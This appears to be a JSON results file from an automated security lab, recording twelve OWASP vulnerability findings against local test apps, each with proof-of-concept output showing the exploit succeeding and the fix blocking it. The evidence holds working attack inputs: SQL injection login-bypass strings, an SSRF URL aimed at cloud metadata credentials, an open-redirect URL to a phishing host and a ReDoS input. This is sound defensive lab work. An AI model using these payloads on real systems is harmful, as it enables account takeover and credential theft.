@@ -1,0 +1,194 @@
+{
+ "001": {
+  "component": "labs/owasp/tier-4-endpoint-stubs/001-broken-access-control-idor/src :: GET /api/documents/{id} :: vuln_class=idor",
+  "id": "owasp-lab-001",
+  "judge_reasoning": null,
+  "poc": {
+   "observed_side_effect": "IDOR CONFIRMED: Alice exfiltrated Bob's confidential document.",
+   "raw_evidence": "==================================================================\n [VULNERABLE] starting src/app.js\n==================================================================\n-- Alice reads her OWN document (id=1): expected, allowed\n{\"servedTo\":\"alice@acme.test\",\"document\":{\"id\":1,\"owner_id\":1,\"tenant_id\":1,\"title\":\"Alice Q3 Notes\",\"body\":\"Alice public-ish notes.\"}}\n-- Alice reads BOB's document (id=2) across tenants: THE ATTACK\n{\"servedTo\":\"alice@acme.test\",\"document\":{\"id\":2,\"owner_id\":2,\"tenant_id\":2,\"title\":\"Globex Acquisition Memo\",\"body\":\"CONFIDENTIAL: Globex will acquire Initech for $4.2B.\"}}\n\n>>> IDOR CONFIRMED: Alice exfiltrated Bob's confidential document.\n\n==================================================================\n [FIXED] starting fixed/app.js\n==================================================================\n-- Alice reads her OWN document (id=1): still allowed\n{\"servedTo\":\"alice@acme.test\",\"document\":{\"id\":1,\"owner_id\":1,\"tenant_id\":1,\"title\":\"Alice Q3 Notes\",\"body\":\"Alice public-ish notes.\"}}\n-- Alice attempts BOB's document (id=2): must be denied\n{\"error\":\"not found\"} [HTTP 404]\n\n>>> FIX VERIFIED: cross-tenant access denied (404).\n",
+   "reproduction_vector": "bash labs/owasp/tier-4-endpoint-stubs/001-broken-access-control-idor/poc.sh  (endpoint: GET /api/documents/{id})",
+   "tool": "poc.sh via GuardedRunner"
+  },
+  "severity": "medium",
+  "target": "http://127.0.0.1:4001",
+  "title": "Broken Access Control (IDOR) [vuln_class=idor]",
+  "verdict": "confirmed",
+  "vuln_class": "idor"
+ },
+ "002": {
+  "component": "labs/owasp/tier-4-endpoint-stubs/002-sql-injection-auth-bypass/src :: POST /api/login :: vuln_class=sqli",
+  "id": "owasp-lab-002",
+  "judge_reasoning": null,
+  "poc": {
+   "observed_side_effect": "SQLi CONFIRMED: authenticated as ADMIN with no password.",
+   "raw_evidence": "== [VULNERABLE] src/app.js ==\n-- Legit login as alice (correct creds):\n{\"message\":\"login ok\",\"session\":\"sess_2\",\"user\":{\"id\":2,\"email\":\"alice@acme.test\",\"role\":\"member\"},\"sqlExecuted\":\"SELECT id, email, role FROM users WHERE email = 'alice@acme.test' AND password = 'alice-password'\"}\n-- Injection payload (no valid password):\n   email = ' OR '1'='1' --\n{\"message\":\"login ok\",\"session\":\"sess_1\",\"user\":{\"id\":1,\"email\":\"admin@acme.test\",\"role\":\"admin\"},\"sqlExecuted\":\"SELECT id, email, role FROM users WHERE email = '' OR '1'='1' -- ' AND password = 'whatever'\"}\n\n>>> SQLi CONFIRMED: authenticated as ADMIN with no password.\n\n== [FIXED] fixed/app.js ==\n-- Same injection payload against the patched endpoint:\n{\"error\":\"invalid credentials\"} [HTTP 401]\n\n-- Legit login still works:\n{\"message\":\"login ok\",\"session\":\"sess_2\",\"user\":{\"id\":2,\"email\":\"alice@acme.test\",\"role\":\"member\"}} [HTTP 200]\n>>> FIX VERIFIED: injection rejected (401), legit login unaffected.\n",
+   "reproduction_vector": "bash labs/owasp/tier-4-endpoint-stubs/002-sql-injection-auth-bypass/poc.sh  (endpoint: POST /api/login)",
+   "tool": "poc.sh via GuardedRunner"
+  },
+  "severity": "medium",
+  "target": "http://127.0.0.1:4002",
+  "title": "SQL Injection -> Authentication Bypass [vuln_class=sqli]",
+  "verdict": "confirmed",
+  "vuln_class": "other"
+ },
+ "003": {
+  "component": "labs/owasp/tier-3-synthetic-apps/003-weak-session-tokens/src :: POST /api/login ; GET /api/me :: vuln_class=weak_session",
+  "id": "owasp-lab-003",
+  "judge_reasoning": null,
+  "poc": {
+   "observed_side_effect": "SESSION FORGERY CONFIRMED: forged sess-1 == admin account.",
+   "raw_evidence": "== [VULNERABLE] src/app.js ==\n-- Mallory (member) logs in:\n   issued token = sess-2   (note the sequential id)\n-- Forge the admin token by decrementing the id -> sess-1:\n   /api/me with sess-1 => {\"user\":{\"id\":1,\"email\":\"admin@acme.test\",\"role\":\"admin\"}}\n>>> SESSION FORGERY CONFIRMED: forged sess-1 == admin account.\n\n== [FIXED] fixed/app.js ==\n-- Mallory logs in; token is now 256-bit random:\n   issued token = 500e86d74ed0145c5fd3441b316368a2eca1e8e9f3f464a7c4908a5be240b5b3\n-- Attempt the old forgery (sess-1):\n   /api/me with sess-1 => {\"error\":\"no session\"} [HTTP 401]\n-- Mallory's real token still resolves to her own (member) account:\n{\"user\":{\"id\":2,\"email\":\"mallory@acme.test\",\"role\":\"member\"}}\n>>> FIX VERIFIED: forged/guessed token rejected; only issued tokens work.\n",
+   "reproduction_vector": "bash labs/owasp/tier-3-synthetic-apps/003-weak-session-tokens/poc.sh  (endpoint: POST /api/login ; GET /api/me)",
+   "tool": "poc.sh via GuardedRunner"
+  },
+  "severity": "medium",
+  "target": "http://127.0.0.1:4003",
+  "title": "Weak / Predictable Session Tokens [vuln_class=weak_session]",
+  "verdict": "confirmed",
+  "vuln_class": "other"
+ },
+ "004": {
+  "component": "labs/owasp/tier-3-synthetic-apps/004-insecure-design-approval-bypass/src :: POST /api/expenses/{id}/transition :: vuln_class=insecure_design",
+  "id": "owasp-lab-004",
+  "judge_reasoning": null,
+  "poc": {
+   "observed_side_effect": "WORKFLOW BYPASS CONFIRMED: expense PAID with zero approvals.",
+   "raw_evidence": "== [VULNERABLE] src/app.js ==\n-- Initial state:\n{\"id\":1,\"owner_id\":1,\"amount\":9999,\"status\":\"draft\"}\n-- Alice (employee, owner) requests transition draft -> paid directly:\n   {\"message\":\"status set to paid\",\"by\":\"alice@acme.test\",\"role\":\"employee\",\"expense\":{\"id\":1,\"owner_id\":1,\"amount\":9999,\"status\":\"paid\"}}\n>>> WORKFLOW BYPASS CONFIRMED: expense PAID with zero approvals.\n\n== [FIXED] fixed/app.js ==\n-- Alice tries the same illegal jump draft -> paid:\n   {\"error\":\"illegal transition draft -> paid (requires from=\\\"finance_approved\\\")\"}\n-- Correct ordered flow (each step by the right role):\n   submit (alice):          {\"message\":\"status set to submitted\",\"by\":\"alice@acme.test\",\"role\":\"employee\",\"expense\":{\"id\":1,\"owner_id\":1,\"amount\":9999,\"status\":\"submitted\"}}\n   manager approve (carol): {\"message\":\"status set to manager_approved\",\"by\":\"carol@acme.test\",\"role\":\"manager\",\"expense\":{\"id\":1,\"owner_id\":1,\"amount\":9999,\"status\":\"manager_approved\"}}\n   finance approve (dave):  {\"message\":\"status set to finance_approved\",\"by\":\"dave@acme.test\",\"role\":\"finance\",\"expense\":{\"id\":1,\"owner_id\":1,\"amount\":9999,\"status\":\"finance_approved\"}}\n   finance pay (dave):      {\"message\":\"status set to paid\",\"by\":\"dave@acme.test\",\"role\":\"finance\",\"expense\":{\"id\":1,\"owner_id\":1,\"amount\":9999,\"status\":\"paid\"}}\n>>> FIX VERIFIED: illegal jump blocked; only the role-ordered flow pays out.\n",
+   "reproduction_vector": "bash labs/owasp/tier-3-synthetic-apps/004-insecure-design-approval-bypass/poc.sh  (endpoint: POST /api/expenses/{id}/transition)",
+   "tool": "poc.sh via GuardedRunner"
+  },
+  "severity": "medium",
+  "target": "http://127.0.0.1:4004",
+  "title": "Insecure Design: Broken Approval Workflow [vuln_class=insecure_design]",
+  "verdict": "confirmed",
+  "vuln_class": "other"
+ },
+ "005": {
+  "component": "labs/owasp/tier-3-synthetic-apps/005-mass-assignment-privesc/src :: PATCH /api/profile ; GET /api/admin/stats :: vuln_class=mass_assignment",
+  "id": "owasp-lab-005",
+  "judge_reasoning": null,
+  "poc": {
+   "observed_side_effect": "PRIV-ESC CONFIRMED: member self-promoted to admin via mass assignment.",
+   "raw_evidence": "== [VULNERABLE] src/app.js ==\n-- Before: Mallory hits the admin endpoint (should be denied):\n{\"error\":\"admins only\"} [HTTP 403]\n-- Attack: PATCH profile with an extra role field:\n{\"message\":\"profile updated\",\"user\":{\"id\":1,\"email\":\"mallory@acme.test\",\"role\":\"admin\",\"display_name\":\"Mallory\"}}\n-- After: Mallory hits the admin endpoint again:\n   {\"secret\":\"ADMIN DASHBOARD: 1,284 tenants, $9.3M MRR\"} [HTTP 200]\n>>> PRIV-ESC CONFIRMED: member self-promoted to admin via mass assignment.\n\n== [FIXED] fixed/app.js ==\n-- Attack: same PATCH with role=admin:\n   {\"message\":\"profile updated\",\"ignoredFields\":[\"role\"],\"user\":{\"id\":1,\"email\":\"mallory@acme.test\",\"role\":\"member\",\"display_name\":\"Mallory\"}}\n-- Admin endpoint after the attempt:\n   {\"error\":\"admins only\"} [HTTP 403]\n>>> FIX VERIFIED: role field ignored; still role=member; admin denied (403).\n",
+   "reproduction_vector": "bash labs/owasp/tier-3-synthetic-apps/005-mass-assignment-privesc/poc.sh  (endpoint: PATCH /api/profile ; GET /api/admin/stats)",
+   "tool": "poc.sh via GuardedRunner"
+  },
+  "severity": "medium",
+  "target": "http://127.0.0.1:4005",
+  "title": "Mass Assignment -> Privilege Escalation [vuln_class=mass_assignment]",
+  "verdict": "confirmed",
+  "vuln_class": "other"
+ },
+ "006": {
+  "component": "labs/owasp/tier-4-endpoint-stubs/006-broken-function-level-authz/src :: GET /api/admin/invites :: vuln_class=bfla",
+  "id": "owasp-lab-006",
+  "judge_reasoning": null,
+  "poc": {
+   "observed_side_effect": "BFLA CONFIRMED: member read every tenant's secret invite tokens.",
+   "raw_evidence": "== [VULNERABLE] src/app.js ==\n-- Legit admin lists invites (expected):\n{\"requestedBy\":\"admin@acme.test\",\"role\":\"admin\",\"invites\":[{\"id\":1,\"tenant\":\"globex\",\"email\":\"cfo@globex.test\",\"role\":\"admin\",\"invite_token\":\"inv_3f9c-GLOBEX-ADMIN\"},{\"id\":2,\"tenant\":\"initech\",\"email\":\"hr@initech.test\",\"role\":\"manager\",\"invite_token\":\"inv_7a21-INITECH-MGR\"}]}\n-- Attack: member Mallory calls the same admin route:\n   {\"requestedBy\":\"mallory@acme.test\",\"role\":\"member\",\"invites\":[{\"id\":1,\"tenant\":\"globex\",\"email\":\"cfo@globex.test\",\"role\":\"admin\",\"invite_token\":\"inv_3f9c-GLOBEX-ADMIN\"},{\"id\":2,\"tenant\":\"initech\",\"email\":\"hr@initech.test\",\"role\":\"manager\",\"invite_token\":\"inv_7a21-INITECH-MGR\"}]}\n>>> BFLA CONFIRMED: member read every tenant's secret invite tokens.\n\n== [FIXED] fixed/app.js ==\n-- Admin still works:\n [HTTP 200]\n-- Member Mallory attempts the admin route:\n   {\"error\":\"forbidden: admin role required\"} [HTTP 403]\n>>> FIX VERIFIED: non-admin denied (403); invite tokens not disclosed.\n",
+   "reproduction_vector": "bash labs/owasp/tier-4-endpoint-stubs/006-broken-function-level-authz/poc.sh  (endpoint: GET /api/admin/invites)",
+   "tool": "poc.sh via GuardedRunner"
+  },
+  "severity": "medium",
+  "target": "http://127.0.0.1:4006",
+  "title": "Broken Function-Level Authorization (BFLA) [vuln_class=bfla]",
+  "verdict": "confirmed",
+  "vuln_class": "other"
+ },
+ "007": {
+  "component": "labs/owasp/tier-3-synthetic-apps/007-cryptographic-failures-plaintext-passwords/src :: POST /api/register ; GET /api/users :: vuln_class=plaintext_credentials",
+  "id": "owasp-lab-007",
+  "judge_reasoning": null,
+  "poc": {
+   "observed_side_effect": "CRYPTO FAILURE CONFIRMED: password stored & served in CLEAR TEXT.",
+   "raw_evidence": "== [VULNERABLE] src/app.js ==\n-- API /api/users response:\n[{\"id\":1,\"email\":\"alice@acme.test\",\"password\":\"hunter2\"}]\n-- Password column AT REST (sqlite3 on the db file):\n   alice@acme.test => hunter2\n>>> CRYPTO FAILURE CONFIRMED: password stored & served in CLEAR TEXT.\n\n== [FIXED] fixed/app.js ==\n-- API /api/users response (no password field):\n[{\"id\":1,\"email\":\"alice@acme.test\"}]\n-- Credential column AT REST:\n   alice@acme.test => 07001414ff695a8c86bd726b7851a1bf:3463275bdffc42d469fa8ccc58ca2f61df53a628e20e88b2fda9fa589dd60720\n-- Login with the real password still succeeds:\n   {\"message\":\"login ok\"} [HTTP 200]\n>>> FIX VERIFIED: stored as salted scrypt hash, not exposed, login works.\n",
+   "reproduction_vector": "bash labs/owasp/tier-3-synthetic-apps/007-cryptographic-failures-plaintext-passwords/poc.sh  (endpoint: POST /api/register ; GET /api/users)",
+   "tool": "poc.sh via GuardedRunner"
+  },
+  "severity": "medium",
+  "target": "http://127.0.0.1:4007",
+  "title": "Cryptographic Failures: Plaintext Password Storage [vuln_class=plaintext_credentials]",
+  "verdict": "confirmed",
+  "vuln_class": "other"
+ },
+ "008": {
+  "component": "labs/owasp/tier-3-synthetic-apps/008-ssrf-document-import/src :: POST /api/documents/import :: vuln_class=ssrf",
+  "id": "owasp-lab-008",
+  "judge_reasoning": null,
+  "poc": {
+   "observed_side_effect": "SSRF CONFIRMED: app fetched internal metadata; IAM creds exfiltrated.",
+   "raw_evidence": "-- Starting the simulated INTERNAL metadata service (127.0.0.1:4208)\n\n== [VULNERABLE] src/app.js ==\n-- Attacker asks the import feature to fetch the internal metadata URL:\n   url = http://127.0.0.1:4208/latest/meta-data/iam/security-credentials/role\n   {\"message\":\"document imported\",\"importedFrom\":\"http://127.0.0.1:4208/latest/meta-data/iam/security-credentials/role\",\"content\":\"{\\\"Code\\\":\\\"Success\\\",\\\"AccessKeyId\\\":\\\"AKIA_FAKE_INTERNAL_0xDEADBEEF\\\",\\\"SecretAccessKey\\\":\\\"FAKE/internal-secret-do-not-exfiltrate\\\",\\\"Token\\\":\\\"FAKE-session-token\\\"}\"}\n>>> SSRF CONFIRMED: app fetched internal metadata; IAM creds exfiltrated.\n\n== [FIXED] fixed/app.js ==\n-- Same SSRF attempt against the guarded import:\n   {\"error\":\"import rejected\",\"detail\":\"destination 127.0.0.1 (127.0.0.1) is a blocked internal address\"} [HTTP 400]\n-- Also blocks the raw cloud metadata IP and file:// scheme:\n   169.254.169.254 => {\"error\":\"import rejected\",\"detail\":\"destination 169.254.169.254 (169.254.169.254) is a blocked internal address\"}\n   file:///etc/passwd => {\"error\":\"import rejected\",\"detail\":\"scheme \\\"file:\\\" not allowed\"}\n>>> FIX VERIFIED: internal/loopback/link-local destinations and non-http schemes refused.\n",
+   "reproduction_vector": "bash labs/owasp/tier-3-synthetic-apps/008-ssrf-document-import/poc.sh  (endpoint: POST /api/documents/import)",
+   "tool": "poc.sh via GuardedRunner"
+  },
+  "severity": "medium",
+  "target": "http://127.0.0.1:4008",
+  "title": "Server-Side Request Forgery (SSRF) [vuln_class=ssrf]",
+  "verdict": "confirmed",
+  "vuln_class": "ssrf"
+ },
+ "009": {
+  "component": "labs/owasp/tier-2-real-library-fixtures/009-express-open-redirect/src :: GET /login?next={url} :: vuln_class=open_redirect",
+  "id": "owasp-lab-009",
+  "judge_reasoning": null,
+  "poc": {
+   "observed_side_effect": "OPEN REDIRECT CONFIRMED: server 302-redirects victims off-site.",
+   "raw_evidence": "-- express version: 4.21.2\n\n== [VULNERABLE] src/app.js ==\n-- Benign: /login?next=/dashboard -> Location: /dashboard\n-- Attack:  /login?next=https://evil.example/phish -> Location: https://evil.example/phish\n-- Protocol-relative: /login?next=//evil.example -> Location: //evil.example\n>>> OPEN REDIRECT CONFIRMED: server 302-redirects victims off-site.\n\n== [FIXED] fixed/app.js ==\n-- https://evil.example/phish -> Location: /dashboard\n-- //evil.example           -> Location: /dashboard\n-- /account (legit local)   -> Location: /account\n>>> FIX VERIFIED: off-site/protocol-relative targets neutralized; local paths preserved.\n",
+   "reproduction_vector": "bash labs/owasp/tier-2-real-library-fixtures/009-express-open-redirect/poc.sh  (endpoint: GET /login?next={url})",
+   "tool": "poc.sh via GuardedRunner"
+  },
+  "severity": "medium",
+  "target": "http://127.0.0.1:4009",
+  "title": "Open Redirect (Express component fixture) [vuln_class=open_redirect]",
+  "verdict": "confirmed",
+  "vuln_class": "other"
+ },
+ "010": {
+  "component": "labs/owasp/tier-1-real-app-reproductions/010-juiceshop-sqli-login-bypass/src :: POST /rest/user/login :: vuln_class=sqli",
+  "id": "owasp-lab-010",
+  "judge_reasoning": null,
+  "poc": {
+   "observed_side_effect": "SQLi CONFIRMED: authenticated as admin@juice-sh.op with no valid password.",
+   "raw_evidence": "== [VULNERABLE] src/app.js (real Juice Shop login query) ==\n-- Legit admin login (admin@juice-sh.op / admin123):\n{\"authentication\":{\"token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJlbWFpbCI6ImFkbWluQGp1aWNlLXNoLm9wIiwicm9sZSI6ImFkbWluIiwiaWQiOjF9.FAKESIG\",\"umail\":\"admin@juice-sh.op\",\"role\":\"admin\"}}\n-- SQLi 'Login Admin' payload (email = ' OR 1=1--):\n   {\"authentication\":{\"token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJlbWFpbCI6ImFkbWluQGp1aWNlLXNoLm9wIiwicm9sZSI6ImFkbWluIiwiaWQiOjF9.FAKESIG\",\"umail\":\"admin@juice-sh.op\",\"role\":\"admin\"},\"sqlExecuted\":\"SELECT * FROM Users WHERE email = '' OR 1=1--' AND password = 'f0e166dc34d14d6c228ffac576c9a43c' AND deletedAt IS NULL\"}\n>>> SQLi CONFIRMED: authenticated as admin@juice-sh.op with no valid password.\n\n== [FIXED] fixed/app.js (parameterized) ==\n-- Same SQLi payload:\n   {\"error\":\"Invalid email or password.\"} [HTTP 401]\n-- Legit admin login still works:\n [HTTP 200]\n>>> FIX VERIFIED: injection rejected (401); real login unaffected.\n",
+   "reproduction_vector": "bash labs/owasp/tier-1-real-app-reproductions/010-juiceshop-sqli-login-bypass/poc.sh  (endpoint: POST /rest/user/login)",
+   "tool": "poc.sh via GuardedRunner"
+  },
+  "severity": "medium",
+  "target": "http://127.0.0.1:4010",
+  "title": "OWASP Juice Shop: SQLi Login Bypass (\"Login Admin\") [vuln_class=sqli]",
+  "verdict": "confirmed",
+  "vuln_class": "other"
+ },
+ "011": {
+  "component": "labs/owasp/tier-2-real-library-fixtures/011-path-to-regexp-redos/src :: CLI (no socket) :: vuln_class=redos",
+  "id": "owasp-lab-011",
+  "judge_reasoning": null,
+  "poc": {
+   "observed_side_effect": "ReDoS CONFIRMED: 0.1.7 spent 2383 ms on one crafted path;",
+   "raw_evidence": "\n== [VULNERABLE] src/app.js (path-to-regexp 0.1.7) ==\n-- Benign path '/london-paris':\nversion=0.1.7 route=\"/:a-:b\" regex=/^\\/(?:([^\\/]+?))-(?:([^\\/]+?))\\/?$/i\ninputLen=13 match=true elapsed_ms=0.0\n-- Malicious path '/' + '-'x80000 + '/x':\nversion=0.1.7 route=\"/:a-:b\" regex=/^\\/(?:([^\\/]+?))-(?:([^\\/]+?))\\/?$/i\ninputLen=80003 match=false elapsed_ms=2382.5\n   (benign 0 ms  vs  malicious 2383 ms)\n\n== [FIXED] fixed/app.js (path-to-regexp 8.2.0) ==\n-- Same malicious path:\nversion=8.2.0 (v8 has no package.json export; pinned via package.json) route=\"/:a-:b\" regex=/^(?:\\/([^\\/]+)-([^\\/-]+))(?:\\/$)?$/i\ninputLen=80003 match=false elapsed_ms=0.2\n-- Benign path still matches:\nversion=8.2.0 (v8 has no package.json export; pinned via package.json) route=\"/:a-:b\" regex=/^(?:\\/([^\\/]+)-([^\\/-]+))(?:\\/$)?$/i\ninputLen=13 match=true elapsed_ms=0.0\n\n>>> ReDoS CONFIRMED: 0.1.7 spent 2383 ms on one crafted path;\n    upgraded 8.2.0 handled the identical input in 0 ms.\n>>> FIX VERIFIED: component upgrade removes the catastrophic backtracking.\n",
+   "reproduction_vector": "bash labs/owasp/tier-2-real-library-fixtures/011-path-to-regexp-redos/poc.sh  (endpoint: CLI (no socket))",
+   "tool": "poc.sh via GuardedRunner"
+  },
+  "severity": "medium",
+  "target": "localhost",
+  "title": "ReDoS in path-to-regexp (component fixture) [vuln_class=redos]",
+  "verdict": "confirmed",
+  "vuln_class": "other"
+ },
+ "012": {
+  "component": "labs/owasp/tier-1-real-app-reproductions/012-juiceshop-basket-idor/src :: GET /rest/basket/{id} :: vuln_class=idor",
+  "id": "owasp-lab-012",
+  "judge_reasoning": null,
+  "poc": {
+   "observed_side_effect": "IDOR CONFIRMED: Jim read the admin's basket (cross-user object access).",
+   "raw_evidence": "== [VULNERABLE] src/app.js (real Juice Shop retrieveBasket) ==\n-- Jim reads his OWN basket (id=2): expected:\n{\"status\":\"success\",\"requestedBy\":\"jim@juice-sh.op\",\"data\":{\"id\":2,\"Products\":[{\"product\":\"Apple Juice (1000ml)\",\"qty\":2}]}}\n-- Jim reads the ADMIN's basket (id=1): THE ATTACK:\n   {\"status\":\"success\",\"requestedBy\":\"jim@juice-sh.op\",\"data\":{\"id\":1,\"Products\":[{\"product\":\"OWASP Juice Shop Coupon (secret admin promo)\",\"qty\":1},{\"product\":\"Melon Bike (54% off voucher)\",\"qty\":1}]}}\n>>> IDOR CONFIRMED: Jim read the admin's basket (cross-user object access).\n\n== [FIXED] fixed/app.js (ownership check on user.bid) ==\n-- Jim's own basket (id=2) still works:\n [HTTP 200]\n-- Jim attempts the admin's basket (id=1):\n   {\"error\":\"Malicious activity detected: basket does not belong to you.\"} [HTTP 401]\n>>> FIX VERIFIED: cross-user basket access denied (401).\n",
+   "reproduction_vector": "bash labs/owasp/tier-1-real-app-reproductions/012-juiceshop-basket-idor/poc.sh  (endpoint: GET /rest/basket/{id})",
+   "tool": "poc.sh via GuardedRunner"
+  },
+  "severity": "medium",
+  "target": "http://127.0.0.1:4012",
+  "title": "OWASP Juice Shop: Basket IDOR (\"View Basket\") [vuln_class=idor]",
+  "verdict": "confirmed",
+  "vuln_class": "idor"
+ }
+}
